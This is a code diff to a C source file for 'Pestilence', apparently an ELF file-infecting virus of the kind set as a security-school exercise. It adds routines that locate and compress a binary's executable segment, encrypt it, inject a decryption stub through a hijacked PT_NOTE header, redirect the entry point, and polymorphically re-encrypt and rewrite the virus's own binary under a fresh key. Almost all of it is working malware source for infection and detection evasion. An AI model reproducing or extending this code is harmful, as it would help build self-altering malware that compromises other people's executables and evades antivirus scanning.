@@ -1,12 +1,72 @@
 #include <ft_pestilence.h>
 #include "stub_code64.h"
 #include "stub_code32.h"
+#include "stub_codePOLY.h"
 /* ------------------------------------------------------------------------- */
 /* Class-specific stages: they read/write the real Elf32 / Elf64 structs     */
 /* from binary->buffer (or p->target_file) and store results in the shared   */
 /*  t_pestilence.                                                                */
 /* These are the only functions that must exist in a 32- and a 64-bit form.  */
 /* ------------------------------------------------------------------------- */
+// Locate the executable segment and record its location/size (always needed:
+// even in the plain fallback the stub's mprotect targets it). Then decide if it
+// can be compressed and cut woody_file: not if it starts at file offset 0 (it holds the
+// ELF header), nor if another segment sits in the PAGE-aligned cut span. On
+// success p->compress = true and p->blob holds the compressed bytes; otherwise
+// p->compress = false, blob = NULL, cut_size = 0 (plain injection fallback).
+// Returns false only on a real error (no exec segment, allocation failure).
+static bool compress_text64(t_pestilence *p)
+{
+    Elf64_Ehdr *ehdr = (Elf64_Ehdr *)p->binary->buffer;
+    Elf64_Phdr *phdr = (Elf64_Phdr *)(p->binary->buffer + ehdr->e_phoff);
+    bool        found = false;
+
+    for(int i = 0; i < ehdr->e_phnum; i++)
+        if(phdr[i].p_type == PT_LOAD && (phdr[i].p_flags & PF_X))
+        {
+            p->seg_idx    = i;
+            p->seg_vaddr  = phdr[i].p_vaddr;
+            p->seg_offset = phdr[i].p_offset;
+            p->origin_len = phdr[i].p_filesz;
+            found = true;
+            break;
+        }
+    if(!found)
+    {
+        return false;
+    }
+    p->cut_size = (p->origin_len + PAGE - 1) & ~(PAGE - 1);
+    // Decide whether the exec segment can be cut woody_file safely.
+    p->compress = true;
+    if(p->seg_offset == 0)                  // cutting would hit the ELF header
+        p->compress = false;
+    else
+        for(int i = 0; i < ehdr->e_phnum; i++)
+        {
+            if(i == p->seg_idx)
+                continue;
+            if(phdr[i].p_offset >= p->seg_offset && phdr[i].p_offset < p->seg_offset + p->cut_size)
+            {
+                p->compress = false;        // another segment sits in the cut span
+                break;
+            }
+        }
+    if(p->compress)
+    {
+        p->blob = compress_rle(p->binary->buffer + p->seg_offset, p->origin_len, &p->blob_size);
+        if(!p->blob)
+        {
+            return false;
+        }
+    }
+    else
+    {
+        p->blob      = NULL;
+        p->blob_size = 0;
+        p->cut_size  = 0;                    // no cut: plain injection fallback
+    }
+    return true;
+}
 
 // Redirect the entry point to the stub and turn the hijacked PT_NOTE into the
 // stub's PT_LOAD.
@@ -74,12 +134,12 @@ static bool assemble_output(t_pestilence *p)
 // Write the new binary in one shot
 static bool write_output(t_pestilence *p, const char *path)
 {
-    long fd = syscall(SYS_openat, AT_FDCWD, path, O_WRONLY | O_TRUNC, 0755);
+    long fd = syscall(SYS_openat, AT_FDCWD, path, O_WRONLY | O_TRUNC | O_CREAT, 0755);
     if(fd == -1)
     {
         return false;
     }
-    if(write(fd, p->target_file, p->target_size) != (ssize_t)p->target_size)
+    if(syscall(SYS_write, fd, p->target_file, p->target_size) != (ssize_t)p->target_size)
     {
         syscall(SYS_close, fd);
         return false;
@@ -89,6 +149,21 @@ static bool write_output(t_pestilence *p, const char *path)
 }
 
 static bool get_marker_offset(const unsigned char *buffer, const size_t limit, const uint32_t marker, size_t *offset)
+{
+    bool found = false;
+    for(size_t k = 0; k + 4 <= limit; k++)
+    {
+        if(*(uint32_t *)(buffer + k) == marker)
+        {
+            *offset = k;
+            found = true;
+            break ;
+        }
+    }
+    return found;
+}
+
+static bool get_marker16_offset(const unsigned char *buffer, const size_t limit, const uint32_t marker, size_t *offset)
 {
     bool found = false;
     for(size_t k = 0; k + 16 <= limit; k++)
@@ -127,11 +202,11 @@ static t_derived_key *recover_key(t_pestilence *p)
     if (stub_off < 0)
         return NULL;
 
-    size_t key_off
+    size_t key_off;
     size_t iv_off;
-    if (!get_marker_offset(stub_code64, stub_code_len64, KEY_MKR, &key_off))
+    if (!get_marker16_offset(stub_codePOLY, stub_code_lenPOLY, KEY_MKR, &key_off))
         return NULL;
-    if (!get_marker_offset(stub_code64, stub_code_len64, IV_MKR,  &iv_off))
+    if (!get_marker16_offset(stub_codePOLY, stub_code_lenPOLY, IV_MKR,  &iv_off))
         return NULL;
 
     t_derived_key *DK = malloc(sizeof(*DK));
@@ -150,6 +225,30 @@ static t_derived_key *recover_key(t_pestilence *p)
     ft_memcpy(DK->iv,  p->binary->buffer + stub_off + iv_off,  16);
 
     return DK;
+}
+
+static size_t recover_marker(t_pestilence *p, const uint32_t marker)
+{
+    Elf64_Ehdr *eh = (Elf64_Ehdr *)p->binary->buffer;
+    Elf64_Phdr *ph = (Elf64_Phdr *)(p->binary->buffer + eh->e_phoff);
+
+    off_t stub_off = -1;
+    for (int i = 0; i < eh->e_phnum; i++) {
+        if (ph[i].p_type == PT_LOAD && ph[i].p_vaddr == eh->e_entry) {
+            stub_off = ph[i].p_offset;
+            break;
+        }
+    }
+    if (stub_off < 0)
+        return (size_t)-1;
+
+    size_t marker_off;
+    if (!get_marker_offset(stub_codePOLY, stub_code_lenPOLY, marker, &marker_off))
+        return (size_t)-1;
+
+    uint32_t v;
+    ft_memcpy(&v, p->binary->buffer + stub_off + marker_off, sizeof v);
+    return v;
 }
 /* ------------------------------------------------------------------------- */
 /* Pipelines                                                                 */
@@ -212,6 +311,7 @@ int infects_script(t_binary *binary, char *full_path)
 int polymorphy(void)
 {
     char *pestilence = "./Pestilence";
+    char *tmp = "./.Pestilence2";
 
     t_binary *binary = ft_calloc(1, sizeof(t_binary));
     if(!binary)
@@ -223,28 +323,60 @@ int polymorphy(void)
     t_pestilence p = {0};
     p.binary = binary;
     if(!elf64_parser(&p))
-        return free_packer(&p, 1);
-    t_derived_key* DK = recover_key(&p);
-    if (key != NULL)
     {
-        // decrypt text
-        // decompress text
-        free(Dk->key);
-        free(Dk->iv);
-        free(Dk);
+        free_binary(binary);
+        return free_packer(&p, 1);
     }
-    if(!compress_text64(&p))
-        return free_packer(&p, 1);
+    t_derived_key* DK = recover_key(&p);
+    if (DK != NULL)
+    {
+        printf("key found\n");
+        size_t blob_off = recover_marker(&p, STUB_CODE_LEN_MKR);
+        size_t blob_size = recover_marker(&p, BLOB_SIZE_MKR);
+        syscall(SYS_mprotect, binary->buffer, binary->file_size, PROT_READ | PROT_WRITE);
+        decrypt(p.binary->buffer + p.entry_off + blob_off, blob_size, DK->key, DK->iv);
+        p.blob = p.binary->buffer + p.entry_off + blob_off;
+        p.blob_size = blob_size;
+        printf("decrypted\n");
+        free(DK->key);
+        free(DK->iv);
+        free(DK);
+    }
+    else
+    {
+        printf("key NOT found\n");
+        if(!compress_text64(&p))
+            return free_packer(&p, 1);
+    }
     p.DK = genkey();
+    if(p.DK.key == NULL || p.DK.iv == NULL)
+    {
+        free_binary(binary);
+        return free_packer(&p, 1);
+    }
+    syscall(SYS_mprotect, binary->buffer, binary->file_size, PROT_READ | PROT_WRITE);
     encrypt(p.blob, p.blob_size, p.DK.key, p.DK.iv);
-    if(!build_stub(&p, stub_code64, stub_code_len64))
+    if(!build_stub_poly(&p, stub_codePOLY, stub_code_lenPOLY))
+    {
+        free_binary(binary);
         return free_packer(&p, 1);
+    }
     if(!assemble_output(&p))
+    {
+        free_binary(binary);
         return free_packer(&p, 1);
+    }
     patch_elf64(&p);
 
-    if(!write_output(&p, pestilence))
+    if(!write_output(&p, tmp))
+    {
+        free_binary(binary);
         return free_packer(&p, 1);
+    }
+    syscall(SYS_renameat, AT_FDCWD, tmp, AT_FDCWD, pestilence);
+
+    printf("Pestilence rewritten\n");
+
     free_binary(binary);
     return free_packer(&p, 0);
 }
